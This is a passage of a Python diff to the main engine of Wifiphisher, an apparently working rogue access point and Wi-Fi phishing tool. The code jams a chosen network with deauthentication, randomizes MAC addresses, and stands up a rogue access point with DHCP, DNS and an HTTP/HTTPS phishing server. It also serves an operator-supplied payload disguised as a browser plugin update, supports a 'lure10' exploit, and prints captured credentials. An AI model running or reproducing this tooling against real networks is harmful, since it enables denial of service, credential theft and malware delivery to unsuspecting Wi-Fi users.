++                print (G + str(number + 1) + W + " - " +
++                       str(templates[template_names[number]]))
++
++            # get user's choice
++            choosen_template = raw_input("\n[" + G + "+" + W +
++                                         "] Choose the [" + G + "num" + W +
++                                         "] of the scenario you wish to use: ")
++
++            # placed to avoid a program crash in case of non integer input
++            try:
++                template_number = int(choosen_template)
++            except ValueError:
++                print "\n[" + R + "-" + W + "] Please input an integer."
++
++                # start from the beginning
++                continue
++
++            if template_number not in range(1, len(template_names) + 1):
++                print ("\n[" + R + "-" + W + "] Wrong input number! please" +
++                       " try again")
++
++                # start from the beginning
++                continue
++
++            # remove 1 from template number which was added for display reasons
++            template_number -= 1
++
++            # return the chosen template
++            return templates[template_names[template_number]]
++
++
++def mon_mac(mon_iface):
++    '''
++    http://stackoverflow.com/questions/159137/getting-mac-address
++    '''
++    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
++    info = fcntl.ioctl(s.fileno(), 0x8927, struct.pack('256s', mon_iface[:15]))
++    mac = ''.join(['%02x:' % ord(char) for char in info[18:24]])[:-1]
++    print ('[' + G + '*' + W + '] Monitor mode: ' + G
++           + mon_iface + W + ' - ' + O + mac + W)
++    return mac
++
++
++def sniff_dot11(mon_iface):
++    """
++    We need this here to run it from a thread.
++    """
++    try:
++        sniff(iface=mon_iface, store=0, prn=cb, stop_filter=stopfilter)
++    except socket.error as e:
++        # Network is down
++        if e.errno == 100:
++            pass
++        else:
++            raise
++
++
++def select_access_point(screen, interface, mac_matcher):
++    """
++    Return the access point the user has selected
++
++    :param screen: A curses window object
++    :param interface: An interface to be used for finding access points
++    :type screen: _curses.curses.window
++    :type interface: NetworkAdapter
++    :return: Choosen access point
++    :rtype: accesspoint.AccessPoint
++    """
++
++    # make cursor invisible
++    curses.curs_set(0)
++
++    # don't wait for user input
++    screen.nodelay(True)
++
++    # start finding access points
++    access_point_finder = recon.AccessPointFinder(interface)
++    if args.lure10_capture:
++        access_point_finder.capture_aps()
++    access_point_finder.find_all_access_points()
++
++    position = 1
++    page_number = 1
++
++    # get window height, length and create a box inside
++    max_window_height, max_window_length = screen.getmaxyx()
++    box = curses.newwin(max_window_height - 9, max_window_length - 5, 4, 3)
++    box.box()
++
++    # calculate the box's maximum number of row's
++    box_height = box.getmaxyx()[0]
++    # subtracting 2 from the height for the border
++    max_row = box_height - 2
++
++    # information regarding access points
++    access_points = list()
++    total_ap_number = 0
++
++    # added so it would go through the first iteration of the loop
++    key = 0
++
++    # show information until user presses Esc key
++    while key != 27:
++
++        # resize the window if it's dimensions have been changed
++        if screen.getmaxyx() != (max_window_height, max_window_length):
++            max_window_height, max_window_length = screen.getmaxyx()
++            box.resize(max_window_height - 9, max_window_length - 5)
++
++            # calculate the box's maximum number of row's
++            box_height = box.getmaxyx()[0]
++            # subtracting 2 from the height for the border
++            max_row = box_height - 2
++
++            # reset the page and position to avoid problems
++            position = 1
++            page_number = 1
++
++        # check if any new access points have been discovered
++        if len(access_point_finder.get_all_access_points()) != total_ap_number:
++            access_points = access_point_finder.get_sorted_access_points()
++            total_ap_number = len(access_points)
++
++        # display the information to the user
++        display_access_points((screen,
++                               box,
++                               access_points,
++                               total_ap_number,
++                               page_number,
++                               position),
++                              mac_matcher)
++
++        # check for key movement and store result
++        key_movement_result = key_movement(
++            (key, position, page_number, max_row, access_points))
++        key = key_movement_result[0]
++        position = key_movement_result[1]
++        page_number = key_movement_result[2]
++
++        # ask for a key input (doesn't block)
++        key = screen.getch()
++
++        # in case ENTER key has been pressed on a valid access point
++        if key == ord("\n") and total_ap_number != 0:
++            # show message and exit
++            screen.addstr(max_window_height - 2, 3, "YOU HAVE SELECTED " +
++                          access_points[position - 1].get_name())
++            screen.refresh()
++            time.sleep(1)
++
++            # turn off access point discovery and return the result
++            access_point_finder.stop_finding_access_points()
++            return access_points[position - 1]
++
++    # turn off access point discovery
++    access_point_finder.stop_finding_access_points()
++
++
++def key_movement(information):
++    """
++    Check for any key movement and return it's result
++
++    :param information: (key, position, page_number, max_row, access_points)
++    :type information: tuple
++    :return: (key, position, page_number)
++    :rtype: tuple
++    """
++
++    # extract all the information
++    key = information[0]
++    position = information[1]
++    page_number = information[2]
++    max_row = information[3]
++    access_points = information[4]
++
++    # in case arrow down key has been pressed
++    if key == curses.KEY_DOWN:
++        # if next item exists move down, otherwise don't move
++        try:
++            access_points[position]
++        except IndexError:
++            key = 0
++            return (key, position, page_number)
++
++        # if next item is in the next page change page and move
++        # down otherwise just move down)
++        if position % max_row == 0:
++            position += 1
++            page_number += 1
++        else:
++            position += 1
++
++    # in case arrow up key has been pressed
++    elif key == curses.KEY_UP:
++        # if not the first item
++        if (position - 1) > 0:
++            # if previous item is in previous page_number, change page
++            # and move up otherwise just move up
++            if (position - 1) % max_row == 0:
++                position -= 1
++                page_number -= 1
++            else:
++                position -= 1
++
++    return (key, position, page_number)
++
++
+ def kill_interfering_procs():
+     """
+     Kill the interfering processes that may interfere the wireless card
+@@ -213,12 +489,16 @@ def __init__(self):
+         self.template_manager = phishingpage.TemplateManager()
+         self.access_point = accesspoint.AccessPoint()
+         self.fw = firewall.Fw()
++        self.em = extensions.ExtensionManager(self.network_manager)
+ 
+     def stop(self):
+         print "[" + G + "+" + W + "] Captured credentials:"
+         for cred in phishinghttp.creds:
+             print cred
+ 
++        # EM depends on Network Manager.
++        # It has to shutdown first.
++        self.em.on_exit()
+         self.network_manager.on_exit()
+         self.template_manager.on_exit()
+         self.access_point.on_exit()
+@@ -255,36 +535,45 @@ def start(self):
+         # to monitor mode. shutdown on any errors
+         try:
+             if args.internetinterface:
+-                if self.network_manager.is_interface_valid(args.internetinterface, "internet"):
++                if self.network_manager.is_interface_valid(
++                        args.internetinterface, "internet"):
+                     internet_interface = args.internetinterface
+                     self.network_manager.unblock_interface(internet_interface)
+             if not args.nojamming:
+                 if args.jamminginterface and args.apinterface:
+-                    if self.network_manager.is_interface_valid(args.jamminginterface, "monitor"):
++                    if self.network_manager.is_interface_valid(
++                            args.jamminginterface, "monitor"):
+                         mon_iface = args.jamminginterface
+                         self.network_manager.unblock_interface(mon_iface)
+-                    if self.network_manager.is_interface_valid(args.apinterface, "AP"):
++                    if self.network_manager.is_interface_valid(
++                            args.apinterface, "AP"):
+                         ap_iface = args.apinterface
+                 else:
+                     mon_iface, ap_iface = self.network_manager.get_interface_automatically()
+                 # display selected interfaces to the user
+-                print ("[{0}+{1}] Selecting {0}{2}{1} interface for the deauthentication "
+-                       "attack\n[{0}+{1}] Selecting {0}{3}{1} interface for creating the "
+-                       "rogue Access Point").format(G, W, mon_iface, ap_iface)
++                print (
++                    "[{0}+{1}] Selecting {0}{2}{1} interface for the deauthentication "
++                    "attack\n[{0}+{1}] Selecting {0}{3}{1} interface for creating the "
++                    "rogue Access Point").format(
++                    G, W, mon_iface, ap_iface)
+ 
+                 # randomize the mac addresses
+                 if not args.no_mac_randomization:
+                     if args.mac_ap_interface:
+-                        self.network_manager.set_interface_mac(ap_iface, args.mac_ap_interface)
++                        self.network_manager.set_interface_mac(
++                            ap_iface, args.mac_ap_interface)
+                     else:
+                         self.network_manager.set_interface_mac_random(ap_iface)
+                     if args.mac_deauth_interface:
+-                        self.network_manager.set_interface_mac(mon_iface, args.mac_deauth_interface)
++                        self.network_manager.set_interface_mac(
++                            mon_iface, args.mac_deauth_interface)
+                     else:
+-                        self.network_manager.set_interface_mac_random(mon_iface)
++                        self.network_manager.set_interface_mac_random(
++                            mon_iface)
+             else:
+                 if args.apinterface:
+-                    if self.network_manager.is_interface_valid(args.apinterface, "AP"):
++                    if self.network_manager.is_interface_valid(
++                            args.apinterface, "AP"):
+                         ap_iface = args.apinterface
+                 else:
+                     ap_iface = self.network_manager.get_interface(True, False)
+@@ -292,12 +581,15 @@ def start(self):
+ 
+                 if not args.no_mac_randomization:
+                     if args.mac_ap_interface:
+-                        self.network_manager.set_interface_mac(ap_iface, args.mac_ap_interface)
++                        self.network_manager.set_interface_mac(
++                            ap_iface, args.mac_ap_interface)
+                     else:
+                         self.network_manager.set_interface_mac_random(ap_iface)
+ 
+-                print ("[{0}+{1}] Selecting {0}{2}{1} interface for creating the "
+-                       "rogue Access Point").format(G, W, ap_iface)
++                print (
++                    "[{0}+{1}] Selecting {0}{2}{1} interface for creating the "
++                    "rogue Access Point").format(
++                    G, W, ap_iface)
+                 # randomize the mac addresses
+                 if not args.no_mac_randomization:
+                     self.network_manager.set_interface_mac_random(ap_iface)
+@@ -344,7 +636,6 @@ def start(self):
+             ap_sel_object = tui.TuiApSel()
+             access_point = curses.wrapper(ap_sel_object.gather_info,
+                                           ap_info_object)
+-
+             # if the user has chosen a access point continue
+             # otherwise shutdown
+             if access_point:
+@@ -360,9 +651,8 @@ def start(self):
+         # get the correct template
+         tui_template_obj = tui.TuiTemplateSelection() 
+         template = tui_template_obj.gather_info(args.phishingscenario, self.template_manager)
+-
+-        print ("[" + G + "+" + W + "] Selecting " + template.get_display_name() +
+-               " template")
++        print ("[" + G + "+" + W + "] Selecting " +
++               template.get_display_name() + " template")
+ 
+         # payload selection for browser plugin update
+         if template.has_payload():
+@@ -370,9 +660,16 @@ def start(self):
+             # copy payload to update directory
+             while not payload_path or not os.path.isfile(payload_path):
+                 # get payload path
+-                payload_path = raw_input("[" + G + "+" + W +
+-                                         "] Enter the [" + G + "full path" + W +
+-                                         "] to the payload you wish to serve: ")
++                payload_path = raw_input(
++                    "[" +
++                    G +
++                    "+" +
++                    W +
++                    "] Enter the [" +
++                    G +
++                    "full path" +
++                    W +
++                    "] to the payload you wish to serve: ")
+                 if not os.path.isfile(payload_path):
+                     print '[' + R + '-' + W + '] Invalid file path!'
+             print '[' + T + '*' + W + '] Using ' + G + payload_path + W + ' as payload '
+@@ -393,7 +690,8 @@ def start(self):
+         # only get logo path if MAC address is present
+         ap_logo_path = False
+         if ap_mac:
+-            ap_logo_path = template.use_file(self.mac_matcher.get_vendor_logo_path(ap_mac))
++            ap_logo_path = template.use_file(
++                self.mac_matcher.get_vendor_logo_path(ap_mac))
+ 
+         template.merge_context({
+             'target_ap_channel': channel or "",
+@@ -419,12 +717,12 @@ def start(self):
+         try:
+             self.access_point.start()
+             self.access_point.start_dhcp_dns()
+-        except:
++        except BaseException:
+             self.stop()
+ 
+         # With configured DHCP, we may now start the web server
+         if not args.internetinterface:
+-        # Start HTTP server in a background thread
++            # Start HTTP server in a background thread
+             print '[' + T + '*' + W + '] Starting HTTP/HTTPS server at ports ' + str(PORT) + ", " + str(SSL_PORT)
+             webserver = Thread(target=phishinghttp.runHTTPServer,
+                                args=(NETWORK_GW_IP, PORT, SSL_PORT, template))
+@@ -439,33 +737,41 @@ def start(self):
+         clients_APs = []
+         APs = []
+ 
+-        deauthentication = None
+         if not args.nojamming:
+-            # set the channel on the deauthenticating interface
+-            self.network_manager.set_interface_channel(mon_iface, int(channel))
+-            # start deauthenticating all client on target access point
+-            deauthentication = deauth.Deauthentication(ap_mac, mon_iface)
++            # Start Extension Manager
++            shared_data = {
++                'target_ap_channel': channel or "",
++                'target_ap_essid': essid or "",
++                'target_ap_bssid': ap_mac or "",
++                'target_ap_encryption': enctype or "",
++                'target_ap_logo_path': ap_logo_path or "",
++                'rogue_ap_mac': ap_mac,
++                'APs': APs_context,
++                'args': args
++            }
++            self.em.set_interface(mon_iface)
++            extensions = DEFAULT_EXTENSIONS
+             if args.lure10_exploit:
+-                deauthentication.add_lure10_beacons(LOCS_DIR + args.lure10_exploit)
+-            deauthentication.deauthenticate()
++                extensions.append(LURE10_EXTENSION)
++            self.em.set_extensions(extensions)
++            self.em.init_extensions(shared_data)
++            self.em.start_extensions()
+ 
+         # Main loop.
+         try:
+             main_info = tui.MainInfo(VERSION, essid, channel, ap_iface,
+-                                     deauthentication, phishinghttp,
++                                     self.em, phishinghttp,
+                                      args)
+             tui_main_object = tui.TuiMain()
+             curses.wrapper(tui_main_object.gather_info, main_info)
+         except KeyboardInterrupt:
+-            if deauthentication != None:
+-                deauthentication.on_exit()
+             self.stop()
+ 
+ 
+ def run():
+     try:
+         print ('[' + T + '*' + W + '] Starting Wifiphisher %s at %s' %
+-            (VERSION, time.strftime("%Y-%m-%d %H:%M")))
++               (VERSION, time.strftime("%Y-%m-%d %H:%M")))
+         engine = WifiphisherEngine()
+         engine.start()
+     except KeyboardInterrupt:
